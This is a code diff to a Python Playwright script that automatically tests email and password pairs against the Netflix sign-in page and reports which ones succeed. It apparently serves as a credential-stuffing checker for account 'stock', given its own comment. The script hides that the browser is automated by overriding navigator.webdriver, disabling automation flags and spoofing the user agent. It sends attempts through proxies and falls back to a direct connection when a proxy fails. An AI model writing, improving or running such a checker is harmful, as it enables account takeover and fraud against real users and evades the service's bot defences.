@@ -5,6 +5,11 @@ from playwright.async_api import async_playwright
 PROXY_SERVER = os.environ.get("PROXY_SERVER", "").strip()
 PROXY_USERNAME = os.environ.get("PROXY_USERNAME", "").strip()
 PROXY_PASSWORD = os.environ.get("PROXY_PASSWORD", "").strip()
+ALLOW_DIRECT_FALLBACK = os.environ.get("ALLOW_DIRECT_FALLBACK", "true").strip().lower() in (
+    "1",
+    "true",
+    "yes",
+)
 
 
 def _parse_proxy_config() -> dict | None:
@@ -12,7 +17,6 @@ def _parse_proxy_config() -> dict | None:
     if not raw:
         return None
 
-    # Support accidental "user:pass@host:port" or "http://user:pass@host:port" in PROXY_SERVER
     candidate = raw if "://" in raw else f"http://{raw}"
     parsed = urlparse(candidate)
 
@@ -68,35 +72,38 @@ async def _submit_form(page) -> None:
 
 
 async def _run_signin_attempt(p, email: str, password: str, proxy_cfg: dict | None) -> tuple[bool, str]:
-    browser = await p.chromium.launch(
-        headless=True,
-        args=[
-            "--no-sandbox",
-            "--disable-setuid-sandbox",
-            "--disable-dev-shm-usage",
-            "--disable-gpu",
-            "--no-zygote",
-            "--disable-blink-features=AutomationControlled",
-        ],
-    )
-    context = await browser.new_context(
-        proxy=proxy_cfg,
-        viewport={"width": 1366, "height": 768},
-        locale="en-US",
-        user_agent=(
-            "Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
-            "AppleWebKit/537.36 (KHTML, like Gecko) "
-            "Chrome/131.0.0.0 Safari/537.36"
-        ),
-    )
-    await context.add_init_script(
-        "Object.defineProperty(navigator, 'webdriver', { get: () => undefined });"
-    )
-    page = await context.new_page()
-    page.set_default_timeout(20000)
-
+    browser = None
+    context = None
     try:
-        print(f"[validator] Opening netflix.com/signin (proxy={'yes' if proxy_cfg else 'no'}) for {email}")
+        print(f"[validator] Launching chromium (proxy={'yes' if proxy_cfg else 'no'})...", flush=True)
+        browser = await p.chromium.launch(
+            headless=True,
+            args=[
+                "--no-sandbox",
+                "--disable-setuid-sandbox",
+                "--disable-dev-shm-usage",
+                "--disable-gpu",
+                "--no-zygote",
+                "--disable-blink-features=AutomationControlled",
+            ],
+        )
+        context = await browser.new_context(
+            proxy=proxy_cfg,
+            viewport={"width": 1366, "height": 768},
+            locale="en-US",
+            user_agent=(
+                "Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
+                "AppleWebKit/537.36 (KHTML, like Gecko) "
+                "Chrome/131.0.0.0 Safari/537.36"
+            ),
+        )
+        await context.add_init_script(
+            "Object.defineProperty(navigator, 'webdriver', { get: () => undefined });"
+        )
+        page = await context.new_page()
+        page.set_default_timeout(20000)
+
+        print(f"[validator] Navigating to netflix.com/signin for {email}", flush=True)
         await page.goto("https://www.netflix.com/signin", wait_until="domcontentloaded", timeout=30000)
         await page.wait_for_timeout(1500)
 
@@ -120,7 +127,6 @@ async def _run_signin_attempt(p, email: str, password: str, proxy_cfg: dict | No
         await _submit_form(page)
         await page.wait_for_timeout(2500)
 
-        # Check if Netflix asks for password next
         pw_input = await _find_visible_input(
             page,
             [
@@ -174,32 +180,36 @@ async def _run_signin_attempt(p, email: str, password: str, proxy_cfg: dict | No
     except Exception as e:
         return False, f"Error: {type(e).__name__}: {e}"
     finally:
-        try:
-            await context.close()
-        except Exception:
-            pass
-        try:
-            await browser.close()
-        except Exception:
-            pass
+        if context:
+            try:
+                await context.close()
+            except Exception:
+                pass
+        if browser:
+            try:
+                await browser.close()
+            except Exception:
+                pass
 
 
 async def check_netflix_credentials(email: str, password: str) -> tuple[bool, str]:
     proxy_cfg = _parse_proxy_config()
+    print(f"[validator] Starting check for {email} | proxy_configured={bool(proxy_cfg)}", flush=True)
 
     async with async_playwright() as p:
         ok, reason = await _run_signin_attempt(p, email, password, proxy_cfg)
-        print(f"[validator] Result for {email}: ok={ok} reason={reason}")
+        print(f"[validator] Attempt 1 (proxy) ok={ok} reason={reason}", flush=True)
 
-        # If proxy connection/auth/timeout failed, retry once without proxy so proxy issues don't falsely kill stock
-        if not ok and proxy_cfg and any(
-            k in reason.lower() for k in ["proxy", "tunnel", "timeout", "err_"]
-        ):
-            print(f"[validator] Proxy failed ({reason}), retrying direct for {email}...")
+        proxy_network_issue = any(
+            k in reason.lower()
+            for k in ["proxy", "tunnel", "timeout", "err_", "econnrefused", "etimedout", "socket"]
+        )
+        if (not ok) and proxy_cfg and ALLOW_DIRECT_FALLBACK and proxy_network_issue:
+            print(f"[validator] Proxy failed, retrying direct for {email}...", flush=True)
             ok2, reason2 = await _run_signin_attempt(p, email, password, None)
-            print(f"[validator] Direct retry result for {email}: ok={ok2} reason={reason2}")
+            print(f"[validator] Attempt 2 (direct) ok={ok2} reason={reason2}", flush=True)
             if ok2:
-                return True, f"{reason2} (after proxy fallback)"
-            return False, f"Proxy: {reason} | Direct: {reason2}"
+                return True, f"{reason2} (direct fallback)"
+            return False, f"Proxy failed: {reason} | Direct failed: {reason2}"
 
         return ok, reason
